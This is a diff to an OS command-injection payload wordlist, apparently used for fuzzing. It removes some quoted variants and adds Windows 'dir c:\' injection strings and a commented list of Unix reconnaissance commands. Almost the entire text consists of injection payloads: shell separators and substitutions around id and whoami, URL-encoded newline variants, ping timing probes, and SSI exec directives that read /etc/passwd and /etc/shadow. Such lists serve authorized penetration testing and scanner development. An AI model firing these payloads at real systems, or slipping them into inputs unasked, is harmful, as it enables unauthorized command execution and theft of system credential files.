@@ -1,46 +1,21 @@
-; whoami  
-| whoami  
-& whoami  
-`whoami`  
-$(whoami)  
-|| whoami  
-%0a whoami  
-%0d%0a whoami
-
-; id; uname -a  
-& id && whoami  
-| echo test | id  
-$(id; hostname)  
-`id && echo vulnerable`  
-
-
 &lt;!--#exec%20cmd=&quot;/bin/cat%20/etc/passwd&quot;--&gt;
 &lt;!--#exec%20cmd=&quot;/bin/cat%20/etc/shadow&quot;--&gt;
 &lt;!--#exec%20cmd=&quot;/usr/bin/id;--&gt;
 &lt;!--#exec%20cmd=&quot;/usr/bin/id;--&gt;
 /index.html|id|
-";id;"
-';id;'
 ;id;
 ;id
 ;netstat -a;
-"|id|"
-'|id|'
+;id;
 |id
 |/usr/bin/id
 |id|
-"|/usr/bin/id|"
-'|/usr/bin/id|'
 |/usr/bin/id|
-"||/usr/bin/id|"
-'||/usr/bin/id|'
 ||/usr/bin/id|
 |id;
 ||/usr/bin/id;
 ;id|
 ;|/usr/bin/id|
-"\n/bin/ls -al\n"
-'\n/bin/ls -al\n'
 \n/bin/ls -al\n
 \n/usr/bin/id\n
 \nid\n
@@ -81,12 +56,8 @@ a|/usr/bin/id
 %0Acat%20/etc/passwd
 %0A/usr/bin/id
 %0Aid
-%22%0A/usr/bin/id%0A%22
-%27%0A/usr/bin/id%0A%27
 %0A/usr/bin/id%0A
 %0Aid%0A
-"& ping -i 30 127.0.0.1 &"
-'& ping -i 30 127.0.0.1 &'
 & ping -i 30 127.0.0.1 &
 & ping -n 30 127.0.0.1 &
 %0a ping -i 30 127.0.0.1 %0a
@@ -97,3 +68,37 @@ a|/usr/bin/id
 %0a id %0a
 `id`
 $;/usr/bin/id
+
+# list of potentially useful unix commands to fuzz inside an os command execution bug 
+uname -n -s
+whoami
+pwd
+last
+cat /etc/passwd
+ls -la /tmp
+ls -la /home
+ping -i 30 127.0.0.1 
+ping 127.0.0.1
+ping -n 30
+
+
++|+Dir+c:\
+$+|+Dir+c:\
+%26%26+|+dir c:\
+$%26%26dir c:\
+%0a+dir+c:\
++|+Dir+c:%255c
+$+|+Dir+c:%255c
+%26%26+|+dir c:%255c
+$%26%26dir+c:%255c
+%0a+dir+c:%255c
++|+Dir+c:%2f
+$+|+Dir+c:%2f
+%26%26+|+dir c:%2f
+$%26%26dir+c:%2f
+%0a+dir+c:%2f
++dir+c:\+|
++|+dir+c:\+|
++|+dir+c:%2f+|
+dir+c:\
+||+dir|c:\
